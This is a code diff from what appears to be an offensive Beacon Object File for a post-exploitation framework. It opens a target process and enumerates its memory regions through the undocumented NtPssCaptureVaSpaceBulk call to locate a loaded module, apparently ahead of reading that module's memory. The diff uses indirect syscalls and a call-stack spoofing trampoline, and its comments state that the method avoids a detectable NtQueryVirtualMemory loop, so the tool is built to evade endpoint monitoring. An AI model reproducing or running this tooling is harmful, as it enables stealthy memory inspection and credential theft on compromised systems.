@@ -116,21 +116,44 @@ typedef struct _BS_OBJECT_ATTRIBUTES {
 
 /* NtPssCaptureVaSpaceBulk structures.
  * These are undocumented. Layout derived from reverse engineering
- * ntdll!NtPssCaptureVaSpaceBulk and confirmed dynamically. */
+ * ntdll!NtPssCaptureVaSpaceBulk and confirmed dynamically.
+ *
+ * Build 29728+: each entry expanded from 16 bytes (VirtualAddress +
+ * SizeInBytes) to 48 bytes (full MEMORY_BASIC_INFORMATION).  The
+ * header remains 16 bytes. Entry size is detected at runtime by
+ * dividing (ReturnLength - sizeof(header)) / NumberOfEntries. */
 
 #define MEMORY_BULK_INFORMATION_FLAG_BASIC  0x00000001u
 
-/* Each entry returned by the bulk query */
+/* Legacy entry format (builds < 29728): 16 bytes */
 typedef struct _MEMORY_RANGE_ENTRY {
     PVOID  VirtualAddress;
     SIZE_T SizeInBytes;
 } MEMORY_RANGE_ENTRY;
 
-/* Input structure for NtPssCaptureVaSpaceBulk */
+/* Extended entry format (build 29728+): 48 bytes.
+ * Identical to MEMORY_BASIC_INFORMATION on x64. */
+typedef struct _MEMORY_RANGE_ENTRY_EX {
+    PVOID   BaseAddress;         /*  0 */
+    PVOID   AllocationBase;      /*  8 */
+    ULONG   AllocationProtect;   /* 16 */
+    USHORT  PartitionId;         /* 20 */
+    USHORT  Reserved1;           /* 22 */
+    SIZE_T  RegionSize;          /* 24 */
+    ULONG   State;               /* 32 */
+    ULONG   Protect;             /* 36 */
+    ULONG   Type;                /* 40 */
+    ULONG   Reserved2;           /* 44 */
+} MEMORY_RANGE_ENTRY_EX;        /* 48 */
+
+#define BS_MEM_IMAGE    0x01000000u
+#define BS_MEM_COMMIT   0x00001000u
+
+/* Input/output header for NtPssCaptureVaSpaceBulk */
 typedef struct _MEMORY_BULK_INFORMATION {
     ULONG   QueryFlags;
     ULONG   NumberOfEntries;
-    PVOID   StartAddress;
+    PVOID   ContinuationAddress;    /* output: next scan start */
 } MEMORY_BULK_INFORMATION;
 
 /* NtQueryVirtualMemory - MemoryImageInformation (class 6) */
@@ -345,17 +368,19 @@ static int do_bulk_stage(SC_ENTRY *sc_op, SC_ENTRY *sc_rvm,
     SIZE_T                     retLen;
     int                        loopMax;
     MEMORY_BULK_INFORMATION    bulkIn;
-    MEMORY_RANGE_ENTRY        *entries;
     ULONG                      numEntries;
     ULONG                      idx;
     MEMORY_BULK_INFORMATION   *outHdr;
-    MEMORY_RANGE_ENTRY        *lastEntry;
+    NTSTATUS                   bulkSt;    /* saved bulk query status */
     BS_MEMORY_IMAGE_INFORMATION imgInfo;
     SIZE_T                     imgRetLen;
     SIZE_T                     pageOff;
     SIZE_T                     pageSize;
     SIZE_T                     chunkSz;
     SIZE_T                     chunkRead;
+    SIZE_T                     entrySz;    /* per-entry byte stride */
+    BYTE                      *entryBase;  /* pointer arithmetic base */
+    PVOID                      entryVA;    /* current entry VA */
 
     heap = g_api.pGetProcessHeap();
     if (!heap) {
@@ -377,97 +402,202 @@ static int do_bulk_stage(SC_ENTRY *sc_op, SC_ENTRY *sc_rvm,
         &cid);
 
     if (!NT_SUCCESS(st) || !hProc) {
-        BeaconPrintf(CALLBACK_ERROR, EFMT("e2", "open 0x%08x"),
-                     (unsigned)st);
+        BeaconPrintf(CALLBACK_ERROR, "e2: 0x%08x", (unsigned)st);
         return 0;
     }
 
     /* ---- Bulk VA enumeration (single syscall) ----
-     * NtPssCaptureVaSpaceBulk returns MEMORY_RANGE_ENTRY array
-     * with VirtualAddress and SizeInBytes for each VA region.
-     * This avoids the distinctive NtQueryVirtualMemory loop. */
+     * NtPssCaptureVaSpaceBulk returns an array of VA region entries.
+     * Entry format varies by OS build:
+     *   Build < 29728: 16-byte MEMORY_RANGE_ENTRY (VA + Size)
+     *   Build 29728+:  48-byte MEMORY_BASIC_INFORMATION
+     * Entry size is detected at runtime from the first batch. */
     bulkBuf = g_api.pRtlAllocateHeap(heap, 0, (SIZE_T)BS_BULK_BUF_SZ);
     if (!bulkBuf) {
         BeaconPrintf(CALLBACK_ERROR, EFMT("e3", "alloc"));
         goto fail_proc;
     }
 
-    scanAddr = NULL;
-    loopMax  = 256;
+    /* Detect entry size from OS build number.
+     * Build 29728+: 48-byte MEMORY_BASIC_INFORMATION entries.
+     * Earlier builds: 16-byte {VirtualAddress, SizeInBytes} entries.
+     * Read PEB.OSBuildNumber (offset 0x120 on x64). */
+    {
+#ifdef _WIN64
+        BYTE  *peb = (BYTE *)__readgsqword(0x60);
+        DWORD  buildNumber = *(DWORD *)(peb + 0x120);
+#else
+        DWORD  buildNumber = 0;
+#endif
+        entrySz = (buildNumber >= 29728)
+                  ? sizeof(MEMORY_RANGE_ENTRY_EX)   /* 48 */
+                  : sizeof(MEMORY_RANGE_ENTRY);     /* 16 */
+    }
+    scanAddr     = NULL;
+    loopMax      = 256;
 
     while (loopMax-- > 0) {
         bof_zero((volatile BYTE *)&bulkIn, sizeof(bulkIn));
-        bulkIn.QueryFlags      = MEMORY_BULK_INFORMATION_FLAG_BASIC;
-        bulkIn.NumberOfEntries = (BS_BULK_BUF_SZ - sizeof(MEMORY_BULK_INFORMATION))
-                                  / sizeof(MEMORY_RANGE_ENTRY);
-        bulkIn.StartAddress    = scanAddr;
+        bulkIn.QueryFlags       = MEMORY_BULK_INFORMATION_FLAG_BASIC;
+        bulkIn.NumberOfEntries  = (ULONG)(
+                                  (BS_BULK_BUF_SZ
+                                   - sizeof(MEMORY_BULK_INFORMATION))
+                                  / entrySz);
+        bulkIn.ContinuationAddress = scanAddr;
 
         /* Copy the input header into the bulk buffer */
         bof_cpy((volatile BYTE *)bulkBuf,
                 (const BYTE *)&bulkIn, sizeof(bulkIn));
 
         retLen = 0;
-        st = g_api.pBulkVa(
+        bulkSt = g_api.pBulkVa(
             hProc,
             scanAddr,
             bulkBuf,
             (SIZE_T)BS_BULK_BUF_SZ,
             &retLen);
 
-        if (!NT_SUCCESS(st) && st != STATUS_BUFFER_OVERFLOW)
+        /* Accept STATUS_SUCCESS, STATUS_MORE_ENTRIES (0x105), and
+         * STATUS_BUFFER_OVERFLOW (0x80000005). Anything else is fatal. */
+        if (!NT_SUCCESS(bulkSt) && bulkSt != STATUS_BUFFER_OVERFLOW) {
+            BeaconPrintf(CALLBACK_ERROR, "e3b: 0x%08x", (unsigned)bulkSt);
             break;
+        }
 
         /* Parse returned entries */
         outHdr = (MEMORY_BULK_INFORMATION *)bulkBuf;
         numEntries = outHdr->NumberOfEntries;
         if (numEntries == 0) break;
 
-        entries = (MEMORY_RANGE_ENTRY *)
-            ((BYTE *)bulkBuf + sizeof(MEMORY_BULK_INFORMATION));
+        /* Bounds-check: ensure entries fit within the buffer */
+        {
+            SIZE_T maxIdx = (BS_BULK_BUF_SZ
+                             - sizeof(MEMORY_BULK_INFORMATION))
+                            / entrySz;
+            if (numEntries > (ULONG)maxIdx)
+                numEntries = (ULONG)maxIdx;
+        }
 
-        for (idx = 0; idx < numEntries && idx < BS_MAX_REGIONS; idx++) {
-            imgRetLen = 0;
-            bof_zero((volatile BYTE *)&imgInfo, sizeof(imgInfo));
+        entryBase = (BYTE *)bulkBuf + sizeof(MEMORY_BULK_INFORMATION);
 
-            st = ISYSCALL6(sc_qvm,
-                hProc,
-                entries[idx].VirtualAddress,
-                (ULONG_PTR)BS_MemoryImageInformation,
-                &imgInfo,
-                (ULONG_PTR)sizeof(imgInfo),
-                &imgRetLen);
+        if (entrySz == sizeof(MEMORY_RANGE_ENTRY_EX)) {
+            /* ---- Build 29728+ path: 48-byte entries ----
+             * Each entry is a full MEMORY_BASIC_INFORMATION.
+             * We read Type directly (no NtQueryVirtualMemory needed).
+             * AllocationBase is the image base for all regions of
+             * the same module. Compute image extent from the entries
+             * to avoid extra syscalls that may crash via the spoof
+             * trampoline on some builds. */
+            for (idx = 0; idx < numEntries && idx < BS_MAX_REGIONS; idx++) {
+                MEMORY_RANGE_ENTRY_EX *ex =
+                    (MEMORY_RANGE_ENTRY_EX *)(entryBase + (SIZE_T)idx * entrySz);
 
-            if (!NT_SUCCESS(st) || imgInfo.ImageBase == NULL ||
-                imgInfo.SizeOfImage == 0)
-                continue;
+                if (ex->Type != BS_MEM_IMAGE || ex->State != BS_MEM_COMMIT)
+                    continue;
+                if (ex->AllocationBase == NULL)
+                    continue;
 
-            if (targetBase != 0) {
-                if ((ULONG_PTR)imgInfo.ImageBase == targetBase) {
+                /* Derive image base and extent from entries.
+                 * AllocationBase = image base. The image extent is
+                 * max(BaseAddress + RegionSize) across all entries
+                 * with the same AllocationBase. */
+                {
+                    ULONG_PTR imgBase = (ULONG_PTR)ex->AllocationBase;
+                    ULONG_PTR imgEnd  = (ULONG_PTR)ex->BaseAddress
+                                        + ex->RegionSize;
+                    ULONG     j;
+
+                    /* Skip if we already found this AllocationBase
+                     * (avoid re-scanning the same module). */
+                    if (found && imgBase == foundBase && targetBase == 0)
+                        continue;
+
+                    /* Scan forward for more regions of the same image */
+                    for (j = idx + 1; j < numEntries && j < BS_MAX_REGIONS; j++) {
+                        MEMORY_RANGE_ENTRY_EX *ej =
+                            (MEMORY_RANGE_ENTRY_EX *)(entryBase + (SIZE_T)j * entrySz);
+                        if ((ULONG_PTR)ej->AllocationBase != imgBase)
+                            break;
+                        if (ej->Type == BS_MEM_IMAGE) {
+                            ULONG_PTR end = (ULONG_PTR)ej->BaseAddress
+                                            + ej->RegionSize;
+                            if (end > imgEnd) imgEnd = end;
+                        }
+                    }
+
+                    if (targetBase != 0) {
+                        if (imgBase == targetBase) {
+                            foundBase = imgBase;
+                            foundSize = imgEnd - imgBase;
+                            found = 1;
+                            break;
+                        }
+                    } else if (!found) {
+                        foundBase = imgBase;
+                        foundSize = imgEnd - imgBase;
+                        found = 1;
+                    }
+
+                    /* Skip entries we already scanned */
+                    idx = j - 1;
+                }
+            }
+        } else {
+            /* ---- Legacy path: 16-byte entries ----
+             * Only VirtualAddress + SizeInBytes. Need per-region
+             * NtQueryVirtualMemory(MemoryImageInformation) calls. */
+            for (idx = 0; idx < numEntries && idx < BS_MAX_REGIONS; idx++) {
+                MEMORY_RANGE_ENTRY *le =
+                    (MEMORY_RANGE_ENTRY *)(entryBase + (SIZE_T)idx * entrySz);
+
+                entryVA = le->VirtualAddress;
+
+                /* Sanity: skip null/kernel addresses */
+                if (entryVA == NULL ||
+                    (ULONG_PTR)entryVA >= 0x00007FFFFFFFFFFFuLL)
+                    continue;
+
+                imgRetLen = 0;
+                bof_zero((volatile BYTE *)&imgInfo, sizeof(imgInfo));
+
+                st = ISYSCALL6(sc_qvm,
+                    hProc,
+                    entryVA,
+                    (ULONG_PTR)BS_MemoryImageInformation,
+                    &imgInfo,
+                    (ULONG_PTR)sizeof(imgInfo),
+                    &imgRetLen);
+
+                if (!NT_SUCCESS(st) || imgInfo.ImageBase == NULL ||
+                    imgInfo.SizeOfImage == 0)
+                    continue;
+
+                if (targetBase != 0) {
+                    if ((ULONG_PTR)imgInfo.ImageBase == targetBase) {
+                        foundBase = (ULONG_PTR)imgInfo.ImageBase;
+                        foundSize = imgInfo.SizeOfImage;
+                        found = 1;
+                        break;
+                    }
+                } else if (!found) {
                     foundBase = (ULONG_PTR)imgInfo.ImageBase;
                     foundSize = imgInfo.SizeOfImage;
                     found = 1;
-                    break;
                 }
-            } else if (!found) {
-                foundBase = (ULONG_PTR)imgInfo.ImageBase;
-                foundSize = imgInfo.SizeOfImage;
-                found = 1;
             }
         }
 
         if (found && targetBase != 0) break;
 
-        /* Advance scan to end of last returned region */
-        if (numEntries > 0) {
-            lastEntry = &entries[numEntries - 1];
-            scanAddr = (PVOID)(
-                (ULONG_PTR)lastEntry->VirtualAddress + lastEntry->SizeInBytes);
-        } else {
-            break;
-        }
+        /* Advance scan: use the continuation address from the
+         * output header.  This is safer than computing from the
+         * last entry because it works regardless of entry size. */
+        scanAddr = outHdr->ContinuationAddress;
+        if (scanAddr == NULL) break;
 
-        /* NtPssCaptureVaSpaceBulk SUCCESS (not overflow) means done */
-        if (NT_SUCCESS(st)) break;
+        /* NtPssCaptureVaSpaceBulk returns STATUS_SUCCESS when all
+         * remaining regions fit in the buffer (no more data). */
+        if (bulkSt == 0) break;
     }
 
     /* Free bulk buffer early */
@@ -475,7 +605,8 @@ static int do_bulk_stage(SC_ENTRY *sc_op, SC_ENTRY *sc_rvm,
     bulkBuf = NULL;
 
     if (!found || foundSize == 0) {
-        BeaconPrintf(CALLBACK_ERROR, EFMT("e4", "no image"));
+        BeaconPrintf(CALLBACK_ERROR, "e4: no image (stride=%u)",
+                     (unsigned)entrySz);
         goto fail_proc;
     }
 
